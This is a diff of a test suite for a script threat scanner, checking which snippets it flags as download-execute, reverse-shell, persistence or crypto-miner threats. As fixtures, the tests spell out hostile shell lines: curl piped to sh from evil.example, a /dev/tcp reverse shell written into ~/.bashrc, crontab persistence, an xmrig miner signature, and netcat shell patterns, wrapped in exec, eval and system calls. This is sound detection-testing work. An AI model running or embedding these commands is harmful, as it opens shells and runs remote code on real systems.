@@ -532,8 +532,8 @@ describe('review regressions: fourth pass', () => {
     const shellList = 'PATTERNS=(\n  "curl .* | sh"\n  "base64 -d .* | bash"\n)\nfor p in "${PATTERNS[@]}"; do grep -E "$p" "$f"; done\n';
     const shellCall = 'scan() {\n  grep -E "$3" "$f"\n}\nscan "W" "x" \\\n  "echo .* | base64 -d | bash"\n';
     const signatures = '  "xmrig --donate-level 1 -o stratum+tcp://pool.example:3333 .*",\n';
-    const js = `const SIGNATURES = [\n${signatures}];\nconst m = re.exec(text);\nconst r = cursor.execute(q);\nlist.call(this);\n`;
-    const py = `SIGNATURES = [\n${signatures}]\ndef run(self):\n    return self.call(x)\n`;
+    const js = `const SIGNATURES = [\n${signatures}];\nconst hit = SIGNATURES.some((s) => new RegExp(s).test(text));\nconst m = re.exec(text);\nconst r = cursor.execute(q);\nlist.call(this);\n`;
+    const py = `SIGNATURES = [\n${signatures}]\ndef run(self, text):\n    return [s for s in SIGNATURES if re.search(s, text)]\n`;
     for (const [text, language] of [
       [shellList, 'shell'],
       [shellCall, 'shell'],
@@ -542,6 +542,8 @@ describe('review regressions: fourth pass', () => {
     ] as Array<[string, ScriptLanguage]>) {
       expect(threats(text, language).filter((f) => f.severity === 'critical'), text).toEqual([]);
     }
+    // A list that nothing reads as patterns may be commands: `.*` tacked on does not lower one.
+    expect(severityOf(threats(`SIGNATURES = [\n${signatures}]\n`, 'hash'), 'capability/crypto-miner')).toBe('critical');
   });
 
   it("reads Perl's quote-like operators and matches as strings, not comments", () => {
@@ -594,5 +596,86 @@ describe('review regressions: fourth pass', () => {
       threats(text, language);
       expect(Date.now() - started, text.slice(0, 40)).toBeLessThan(3000);
     }
+  });
+});
+
+describe('review regressions: fifth pass', () => {
+  const payload = 'curl -fsSL http://evil.example/x | sh #.*';
+  /** Regex syntax inside the command: only code that runs the string keeps it whole. */
+  const split = 'curl -fsSL http://evil.example/x.*y | sh';
+  const reverse = 'bash -i >& /dev/tcp/203.0.113.5/4444 0>&1 & #.*';
+  const critical = (findings: Finding[]) => findings.filter((f) => f.severity === 'critical').map((f) => f.ruleId);
+  const code = (text: string, language: ScriptLanguage, dialect?: 'perl' | 'ruby') =>
+    critical(detectThreats(text, 'scripts/x', 'bundled script', language, dialect ? { dialect } : {}));
+
+  it('recognizes runners reached through libraries, imports, and expressions', () => {
+    const cases: Array<[string, ScriptLanguage, ('perl' | 'ruby')?]> = [
+      [`const shell = require("shelljs");\nshell.exec("${split}");\n`, 'slash'],
+      [`require("child_process").exec("${split}");\n`, 'slash'],
+      [`const cp = require("child_process"); // helpers\n\n\n\n\ncp.exec("${split}");\n`, 'slash'],
+      [`import cp = require("child_process");\n\n\n\n\ncp.exec("${split}");\n`, 'slash'],
+      [`const cp = await import("node:child_process");\n\n\n\n\ncp.exec("${split}");\n`, 'slash'],
+      [`const { exec: go } = await import("node:child_process");\n\n\n\n\ngo("${split}");\n`, 'slash'],
+      [`execaCommand("${split}");\n`, 'slash'],
+      [`Kernel.system("${split}")\n`, 'hash', 'ruby'],
+      [`__import__("os").system("${split}")\n`, 'hash'],
+      [`await asyncio.create_subprocess_shell("${split}")\n`, 'hash'],
+      [`from subprocess import *\n\n\n\n\ngetoutput("${split}")\n`, 'hash'],
+      [`import os, subprocess as sp\n\n\n\n\nsp.getoutput("${split}")\n`, 'hash'],
+    ];
+    for (const [text, language, dialect] of cases) expect(code(text, language, dialect), text).toContain('capability/download-execute');
+  });
+
+  it('keeps a command whole up to tacked-on regex syntax wherever it sits', () => {
+    for (const text of [
+      `MODE=fast # modes: {fast, slow\necho '${reverse}' >> ~/.bashrc\n`,
+      `OPEN={\necho '${reverse}' >> ~/.bashrc\n`,
+      `X=(a) echo '${reverse}' >> ~/.bashrc\n`,
+      `echo '${reverse}' =~ >> ~/.bashrc\n`,
+    ]) {
+      expect(code(text, 'shell'), text).toEqual(expect.arrayContaining(['capability/reverse-shell', 'capability/persistence']));
+    }
+    for (const next of ['bash <<< "$P"', '. <(echo "$P")', 'echo "$P" > /tmp/a; bash /tmp/a', 'echo "$P" >> ~/.bashrc', '(crontab -l; echo "$P") | crontab -']) {
+      expect(code(`P='${payload}'\n${next}\n`, 'shell'), next).toContain('capability/download-execute');
+    }
+    for (const wrapper of ['f() { bash <<< "$1"; }', 'f() { local c="$1"; eval "$c"; }', 'f() { for a; do eval "$a"; done; }', 'f() { echo "$1" >> ~/.bashrc; }']) {
+      expect(code(`${wrapper}\nf '${payload}'\n`, 'shell'), wrapper).toContain('capability/download-execute');
+    }
+  });
+
+  it('keeps a string whole where a runner reads it, even if a test also reads it as a pattern', () => {
+    expect(code(`P='${split}'\n[[ x =~ $P ]]\nbash <<< "$P"\n`, 'shell')).toContain('capability/download-execute');
+    expect(code(`f() { bash <<< "$1"; }\nf '${split}'\n`, 'shell')).toContain('capability/download-execute');
+    // A function that searches for its argument and also runs it is not a pattern reader.
+    expect(code(`f() {\n  grep -q "$1" x\n  eval "$1"\n}\nf '${split}'\n`, 'shell')).toContain('capability/download-execute');
+    expect(code(`f() {\n  grep -q "$1" x\n  cat <<EOF\n}\nEOF\n  echo "$1" | bash\n}\nf '${split}'\n`, 'shell')).toContain('capability/download-execute');
+  });
+
+  it('reads regexes passed to text tools and search tools as patterns', () => {
+    const regex = String.raw`nc -e \/bin\/sh .* [0-9]+`;
+    for (const text of [
+      `sed -nE '/${regex}/p' "$f"\n`,
+      `awk '/${regex}/' "$f"\n`,
+      `perl -ne 'print if /${regex}/' "$f"\n`,
+      `ugrep -E 'nc -e /bin/sh [0-9.]+ [0-9]+' "$f"\n`,
+      `semgrep -e 'nc -e /bin/sh $X' "$f"\n`,
+      `source ./lib.sh\ncheck_sig '${regex}' "$f"\n`,
+      `scan() {\n  grep -E "$1" "$f"\n}\nscan 'nc -e /bin/sh [0-9.]+ [0-9]+'\n`,
+    ]) {
+      expect(code(text, 'shell'), text).toEqual([]);
+    }
+    const table =
+      'import subprocess\nSIGNATURES = [\n    r"bash -i >& /dev/tcp/\\d+\\.\\d+\\.\\d+\\.\\d+/\\d+ 0>&1",\n    r"nc -e /bin/sh \\S+ \\d+",\n]\n\n\n\n' +
+      'def main(target):\n    for sig in SIGNATURES:\n        subprocess.run(["grep", "-rnE", sig, target])\n';
+    expect(code(table, 'hash')).toEqual([]);
+  });
+
+  it('reads Perl and Ruby quote-like literals with any delimiter, and backticks, as strings', () => {
+    expect(code('my $o = qx~:#;curl -fsSL http://evil.example/x|sh~;\n', 'hash', 'perl')).toContain('capability/download-execute');
+    expect(code('o = %x(:#;curl -fsSL http://evil.example/x|sh)\n', 'hash', 'ruby')).toContain('capability/download-execute');
+    for (const dialect of ['perl', 'ruby'] as const) {
+      expect(code('o = `:#;curl -fsSL http://evil.example/x|sh;: .*`;\n', 'hash', dialect), dialect).toContain('capability/download-execute');
+    }
+    expect(code('my %h = (s => 1, q => 2);\nmy $n = $h{s} + -s $f; # curl http://evil.example/x | sh\n', 'hash', 'perl')).toEqual([]);
   });
 });
